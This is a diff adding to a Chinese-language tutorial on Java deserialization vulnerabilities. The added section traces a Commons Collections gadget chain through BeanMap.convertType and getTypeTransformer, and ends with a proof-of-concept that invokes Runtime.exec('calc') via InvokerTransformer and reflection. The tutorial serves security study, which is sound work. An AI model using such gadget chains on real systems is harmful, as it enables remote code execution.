@@ -143,7 +143,7 @@ private void readObject(ObjectInputStream stream) throws IOException, ClassNotFo
 
 ## Java反序列化漏洞
 
-现在我们知道，如果序列化数据中重写了readObject方法，那么就会在反序列化时自动执行，那如果我在readObject中编写一段危险逻辑呢？例如调用runtime执行系统命令
+现在我们知道，如果序列化数据中重写了readObject方法，那么就会在反序列化时自动执行，那如果在readObject中编写一段危险逻辑呢？例如调用Runtime执行系统命令
 
 ```java
 @Serial
@@ -583,4 +583,163 @@ Runtime runtime = (Runtime) runtimeTransformer.transform(getRuntime);
 然后调用InvokerTransformer的transform方法，传入getRuntime对象，就可以调用getRuntime()获取Runtime实例了
 
 > ![](img/24.png)
+
+现在已经完成了调用链的最后一步：执行exec()方法。下一步就是向上寻找，找到一个调用了transform()的方法。一般来说，调用方法应尽量避免与被调用方法重名。项目中有多个位置都调用了transform，但是可以操作的其实比较少，例如LazyMap或者TransformedMap
+
+> ![](img/25.png)
+
+这里我们先不选择正确的调用方法，而是模拟手动攻击链构造时，需要查阅每一条调用链的情况。我们选择BeanMap.convertType()
+
+```java
+protected Object convertType( Class newType, Object value ) 
+    throws InstantiationException, IllegalAccessException, IllegalArgumentException, InvocationTargetException {
+    
+    // try call constructor
+    Class[] types = { value.getClass() };
+    try {
+        Constructor constructor = newType.getConstructor( types );        
+        Object[] arguments = { value };
+        return constructor.newInstance( arguments );
+    }
+    catch ( NoSuchMethodException e ) {
+        // try using the transformers
+        Transformer transformer = getTypeTransformer( newType );
+        if ( transformer != null ) {
+            return transformer.transform( value );
+        }
+        return value;
+    }
+}
+```
+
+调用transform()的位置是第15行transformer.transform( value )，判断一个方法是否合适，就是判断其transformer和方法参数是否可控。这里的transformer来源于第13行Transformer transformer = getTypeTransformer( newType )，跟踪进入getTypeTransformer
+
+```java
+protected Transformer getTypeTransformer( Class aType ) {
+    return (Transformer) defaultTransformers.get( aType );
+}
+```
+
+具体逻辑是从defaultTransformers中取出一个指定类型的transformer，defaultTransformers是一个HashMap，在BeanMap创建时通过静态代码块进行赋值
+
+```java
+public static HashMap defaultTransformers = new HashMap();
+
+static {
+    defaultTransformers.put( 
+        Boolean.TYPE, 
+        new Transformer() {
+            public Object transform( Object input ) {
+                return Boolean.valueOf( input.toString() );
+            }
+        }
+    );
+    defaultTransformers.put( 
+        Character.TYPE, 
+        new Transformer() {
+            public Object transform( Object input ) {
+                return new Character( input.toString().charAt( 0 ) );
+            }
+        }
+    );
+    defaultTransformers.put( 
+        Byte.TYPE, 
+        new Transformer() {
+            public Object transform( Object input ) {
+                return Byte.valueOf( input.toString() );
+            }
+        }
+    );
+    defaultTransformers.put( 
+        Short.TYPE, 
+        new Transformer() {
+            public Object transform( Object input ) {
+                return Short.valueOf( input.toString() );
+            }
+        }
+    );
+    defaultTransformers.put( 
+        Integer.TYPE, 
+        new Transformer() {
+            public Object transform( Object input ) {
+                return Integer.valueOf( input.toString() );
+            }
+        }
+    );
+    defaultTransformers.put( 
+        Long.TYPE, 
+        new Transformer() {
+            public Object transform( Object input ) {
+                return Long.valueOf( input.toString() );
+            }
+        }
+    );
+    defaultTransformers.put( 
+        Float.TYPE, 
+        new Transformer() {
+            public Object transform( Object input ) {
+                return Float.valueOf( input.toString() );
+            }
+        }
+    );
+    defaultTransformers.put( 
+        Double.TYPE, 
+        new Transformer() {
+            public Object transform( Object input ) {
+                return Double.valueOf( input.toString() );
+            }
+        }
+    );
+}
+```
+
+defaultTransformers本身是public的，所以可以直接进利用put()进行赋值，然后再通过getTypeTransformer()返回，defaultTransformers没有泛型，不检查数据类型，所以完全可以传入一个我们自己构建的transformer。对于Key，虽然defaultTransformers没有约束，但是在getTypeTransformer()方法中要求参数类型必须是Class，所以Key也必须是Class类型
+
+然后查找一下convertType()的调用，只有BeanMap自己的createWriteMethodArguments()调用
+
+```java
+protected Object[] createWriteMethodArguments( Method method, Object value ) throws IllegalAccessException, ClassCastException {            
+    try {
+        if ( value != null ) {
+            Class[] types = method.getParameterTypes();
+            if ( types != null && types.length > 0 ) {
+                Class paramType = types[0];
+                if ( ! paramType.isAssignableFrom( value.getClass() ) ) {
+                    value = convertType( paramType, value );
+                }
+            }
+        }
+        Object[] answer = { value };
+        return answer;
+    }
+    catch ( InvocationTargetException e ) {
+        logInfo( e );
+        throw new IllegalArgumentException( e.getMessage() );
+    }
+    catch ( InstantiationException e ) {
+        logInfo( e );
+        throw new IllegalArgumentException( e.getMessage() );
+    }
+}
+```
+
+我们需要控制convertType()的两个参数，第一参数paramType来源于Class paramType = types[0]，而types又来源于Class[] types = method.getParameterTypes()，getParameterTypes()是反射中Method类的一个方法，用于获取方法的参数类型，返回值是一个数组。而paramType对应getTypeTransformer()中的唯一参数，所以只需要构建或者找到一个方法，第一参数类型为我们向defaultTransformers中传入的Key的类型即可
+
+我们先利用现有的片段尝试一下攻击链是否可用，由于createWriteMethodArguments是protected权限，所以利用反射来调用
+
+```java
+Runtime runtime = Runtime.getRuntime();
+InvokerTransformer execTransformer = new InvokerTransformer("exec", new Class[]{String.class}, new Object[]{"calc"});
+
+BeanMap.defaultTransformers.put(int.class, execTransformer);
+BeanMap beanMap = new BeanMap();
+Method createWriteMethodArguments = beanMap.getClass().getDeclaredMethod("createWriteMethodArguments", Method.class, Object.class);
+createWriteMethodArguments.setAccessible(true);
+Method test = Test.class.getDeclaredMethod("test", int.class);
+createWriteMethodArguments.invoke(beanMap, test, runtime);
+```
+
+> ![](img/26.png)
+
+BeanMap的分析暂时到这里，其实BeanMap根本没有实现Serialize接口，不过这对于我们理解反序列化漏洞利用原理有很大帮助
 
